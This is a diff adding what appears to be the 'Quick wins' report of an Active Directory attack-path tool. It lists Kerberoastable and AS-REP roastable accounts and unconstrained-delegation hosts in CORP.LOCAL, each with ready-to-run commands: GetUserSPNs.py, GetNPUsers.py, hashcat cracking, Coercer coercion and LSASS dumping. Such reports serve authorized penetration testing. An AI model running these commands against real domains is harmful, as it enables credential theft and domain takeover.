@@ -1,0 +1,31 @@
+Quick wins
+==========
+
+[CRITICAL] Kerberoastable account (privileged!) - user SVC_SQL@CORP.LOCAL
+  SVC_SQL@CORP.LOCAL has a Service Principal Name set, so any authenticated domain user can request its Kerberos service ticket and crack it offline for the account's plaintext password. This account is a privileged (admincount/high-value) principal, so cracking it is a direct win.
+  Try: GetUserSPNs.py DOMAIN/user:pass -dc-ip <dc> -request -outputfile spns.txt   # then: hashcat -m 13100 spns.txt wordlist.txt   (target: SVC_SQL@CORP.LOCAL)
+
+[CRITICAL] Kerberoastable account (privileged!) - user SVC_WEB@CORP.LOCAL
+  SVC_WEB@CORP.LOCAL has a Service Principal Name set, so any authenticated domain user can request its Kerberos service ticket and crack it offline for the account's plaintext password. This account is a privileged (admincount/high-value) principal, so cracking it is a direct win.
+  Try: GetUserSPNs.py DOMAIN/user:pass -dc-ip <dc> -request -outputfile spns.txt   # then: hashcat -m 13100 spns.txt wordlist.txt   (target: SVC_WEB@CORP.LOCAL)
+
+[CRITICAL] Kerberoastable account (privileged!) - user SVC_BACKUP@CORP.LOCAL
+  SVC_BACKUP@CORP.LOCAL has a Service Principal Name set, so any authenticated domain user can request its Kerberos service ticket and crack it offline for the account's plaintext password. This account is a privileged (admincount/high-value) principal, so cracking it is a direct win.
+  Try: GetUserSPNs.py DOMAIN/user:pass -dc-ip <dc> -request -outputfile spns.txt   # then: hashcat -m 13100 spns.txt wordlist.txt   (target: SVC_BACKUP@CORP.LOCAL)
+
+[CRITICAL] Computer configured for unconstrained delegation - computer WS07.CORP.LOCAL
+  WS07.CORP.LOCAL is trusted for unconstrained delegation, which caches a full TGT in memory for every account that authenticates to it. Coerce a Domain Controller or privileged account to connect, then dump the TGT.
+  Try: Coercer coerce -l <you> -t WS07.CORP.LOCAL -u user -p pass -d DOMAIN   # then dump LSASS on WS07.CORP.LOCAL for the cached TGT
+
+[CRITICAL] Computer configured for unconstrained delegation - computer DC01.CORP.LOCAL
+  DC01.CORP.LOCAL is trusted for unconstrained delegation, which caches a full TGT in memory for every account that authenticates to it. Coerce a Domain Controller or privileged account to connect, then dump the TGT.
+  Try: Coercer coerce -l <you> -t DC01.CORP.LOCAL -u user -p pass -d DOMAIN   # then dump LSASS on DC01.CORP.LOCAL for the cached TGT
+
+[HIGH] AS-REP roastable account (no Kerberos preauth) - user LEGACY1@CORP.LOCAL
+  LEGACY1@CORP.LOCAL has 'Do not require Kerberos preauthentication' set, so you can request an AS-REP for it with no credentials at all and crack it offline.
+  Try: GetNPUsers.py DOMAIN/ -usersfile users.txt -no-pass -dc-ip <dc>   # then: hashcat -m 18200 asrep.txt wordlist.txt   (target: LEGACY1@CORP.LOCAL)
+
+[HIGH] AS-REP roastable account (no Kerberos preauth) - user LEGACY2@CORP.LOCAL
+  LEGACY2@CORP.LOCAL has 'Do not require Kerberos preauthentication' set, so you can request an AS-REP for it with no credentials at all and crack it offline.
+  Try: GetNPUsers.py DOMAIN/ -usersfile users.txt -no-pass -dc-ip <dc>   # then: hashcat -m 18200 asrep.txt wordlist.txt   (target: LEGACY2@CORP.LOCAL)
+
